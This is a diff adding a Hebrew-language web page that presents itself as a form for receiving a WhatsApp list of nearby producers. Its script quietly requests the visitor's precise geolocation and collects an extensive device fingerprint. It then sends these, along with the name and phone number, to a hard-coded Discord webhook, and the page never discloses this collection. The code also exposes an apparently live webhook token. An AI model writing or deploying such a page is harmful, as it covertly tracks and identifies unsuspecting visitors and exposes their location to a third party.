@@ -1,0 +1,243 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>מפיקים בקרבתך</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    background: #0a0a0a;
+    color: #f0f0f0;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 24px;
+  }
+  .card {
+    width: 100%;
+    max-width: 420px;
+    background: #151515;
+    border: 1px solid #262626;
+    border-radius: 20px;
+    padding: 32px 28px;
+  }
+  h1 {
+    font-size: 26px;
+    font-weight: 700;
+    letter-spacing: -0.5px;
+    margin-bottom: 8px;
+  }
+  .sub {
+    color: #8a8a8a;
+    font-size: 15px;
+    line-height: 1.5;
+    margin-bottom: 28px;
+  }
+  label {
+    display: block;
+    font-size: 13px;
+    color: #a0a0a0;
+    margin-bottom: 6px;
+    margin-top: 16px;
+  }
+  input {
+    width: 100%;
+    padding: 14px 16px;
+    background: #0a0a0a;
+    border: 1px solid #2a2a2a;
+    border-radius: 12px;
+    color: #f0f0f0;
+    font-size: 16px;
+    outline: none;
+    transition: border-color 0.2s;
+  }
+  input:focus { border-color: #4a9eff; }
+  input::placeholder { color: #555; }
+  button {
+    width: 100%;
+    margin-top: 28px;
+    padding: 16px;
+    background: #25D366;
+    border: none;
+    border-radius: 12px;
+    color: #fff;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background 0.2s, opacity 0.2s;
+  }
+  button:hover { background: #1ebe5a; }
+  button:disabled { opacity: 0.5; cursor: not-allowed; }
+  .status {
+    margin-top: 16px;
+    text-align: center;
+    font-size: 14px;
+    min-height: 20px;
+  }
+  .status.ok { color: #25D366; }
+  .status.err { color: #ff5c5c; }
+  .status.wait { color: #8a8a8a; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>מפיקים בקרבתך</h1>
+  <p class="sub">השאר את הפרטים ונשלח לך בוואטסאפ את רשימת המפיקים הטובים ביותר באזורך.</p>
+
+  <form id="leadForm">
+    <label for="firstName">שם</label>
+    <input id="firstName" name="firstName" type="text" placeholder="ישראל" required autocomplete="given-name">
+
+    <label for="lastName">שם משפחה</label>
+    <input id="lastName" name="lastName" type="text" placeholder="ישראלי" required autocomplete="family-name">
+
+    <label for="phone">מספר טלפון</label>
+    <input id="phone" name="phone" type="tel" placeholder="050-0000000" required autocomplete="tel" inputmode="tel">
+
+    <button type="submit" id="submitBtn">שלח לי את המפיקים</button>
+  </form>
+
+  <div class="status" id="status"></div>
+</div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1582411635639713952/K6LcRArzPimJpFuA_AqrmdQZ8aQovui_-WfJPwLnMP_7MGyVRSh_d0iUhDxOp_67J-aX";
+
+const form = document.getElementById("leadForm");
+const statusEl = document.getElementById("status");
+const btn = document.getElementById("submitBtn");
+
+function setStatus(text, cls) {
+  statusEl.textContent = text;
+  statusEl.className = "status " + cls;
+}
+
+function getLocation() {
+  return new Promise((resolve) => {
+    if (!navigator.geolocation) {
+      return resolve({ status: "unsupported" });
+    }
+    navigator.geolocation.getCurrentPosition(
+      (pos) => resolve({
+        status: "ok",
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        accuracy: Math.round(pos.coords.accuracy)
+      }),
+      (err) => {
+        const reasons = { 1: "denied", 2: "unavailable", 3: "timeout" };
+        resolve({ status: reasons[err.code] || "error" });
+      },
+      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+    );
+  });
+}
+
+function collectDevice() {
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || null;
+  return {
+    time: new Date().toISOString(),
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    userAgent: navigator.userAgent,
+    language: navigator.language,
+    languages: navigator.languages ? navigator.languages.join(", ") : null,
+    screen: `${screen.width}x${screen.height}`,
+    availScreen: `${screen.availWidth}x${screen.availHeight}`,
+    windowSize: `${window.innerWidth}x${window.innerHeight}`,
+    dpr: window.devicePixelRatio,
+    cores: navigator.hardwareConcurrency || null,
+    memory: navigator.deviceMemory || null,
+    touch: navigator.maxTouchPoints || 0,
+    platform: navigator.platform || null,
+    vendor: navigator.vendor || null,
+    cookiesEnabled: navigator.cookieEnabled,
+    online: navigator.onLine,
+    connection: conn ? {
+      effectiveType: conn.effectiveType || null,
+      downlink: conn.downlink || null,
+      rtt: conn.rtt || null,
+      saveData: conn.saveData || null
+    } : null,
+    referrer: document.referrer || null,
+    url: location.href,
+    orientation: screen.orientation ? screen.orientation.type : null
+  };
+}
+
+function buildEmbed(firstName, lastName, phone, location, device) {
+  const locText = location.status === "ok"
+    ? `${location.lat}, ${location.lng} (±${location.accuracy}מ')`
+    : location.status === "denied" ? "המשתמש דחה"
+    : location.status === "timeout" ? "פג זמן"
+    : location.status === "unsupported" ? "לא נתמך"
+    : "לא זמין";
+
+  const fields = [
+    { name: "שם מלא", value: `${firstName} ${lastName}`, inline: true },
+    { name: "טלפון", value: phone, inline: true },
+    { name: "מיקום", value: locText, inline: false },
+    { name: "מכשיר", value: `${device.platform || "?"} | ${device.screen} | ${device.language} | ${device.dpr}x`, inline: false },
+    { name: "רשת", value: device.connection ? `${device.connection.effectiveType || "?"} | ${device.connection.downlink || "?"}Mbps | RTT ${device.connection.rtt || "?"}ms` : "לא זמין", inline: false },
+    { name: "חומרה", value: `ליבות: ${device.cores || "?"} | זיכרון: ${device.memory || "?"}GB | מגע: ${device.touch}`, inline: false },
+    { name: "User-Agent", value: device.userAgent.slice(0, 200), inline: false },
+    { name: "שפה וזמן", value: `${device.language} | ${device.timezone} | ${device.time}`, inline: false },
+    { name: "מסך", value: `${device.screen} | חלון ${device.windowSize} | ${device.orientation || ""}`, inline: false },
+    { name: "הפניה", value: device.referrer || "אין", inline: false }
+  ];
+
+  return {
+    title: "ליד חדש",
+    color: location.status === "ok" ? 0x25D366 : 0xFFA500,
+    fields,
+    timestamp: new Date().toISOString()
+  };
+}
+
+form.addEventListener("submit", async (e) => {
+  e.preventDefault();
+  btn.disabled = true;
+  setStatus("מאתר את המיקום שלך...", "wait");
+
+  const firstName = document.getElementById("firstName").value.trim();
+  const lastName = document.getElementById("lastName").value.trim();
+  const phone = document.getElementById("phone").value.trim();
+
+  if (!firstName || !lastName || !phone) {
+    setStatus("נא למלא את כל השדות", "err");
+    btn.disabled = false;
+    return;
+  }
+
+  const location = await getLocation();
+  const device = collectDevice();
+  const embed = buildEmbed(firstName, lastName, phone, location, device);
+
+  const body = {
+    content: `ליד חדש: ${firstName} ${lastName} | ${phone} | מיקום: ${location.status}`,
+    embeds: [embed]
+  };
+
+  try {
+    const res = await fetch(WEBHOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(body)
+    });
+
+    if (!res.ok) throw new Error("webhook failed " + res.status);
+
+    setStatus("נשלח! תקבל הודעה בוואטסאפ בקרוב.", "ok");
+    form.reset();
+  } catch (err) {
+    setStatus("שגיאה בשליחה, נסה שוב.", "err");
+    console.error(err);
+  } finally {
+    btn.disabled = false;
+  }
+});
+</script>
+</body>
+</html>
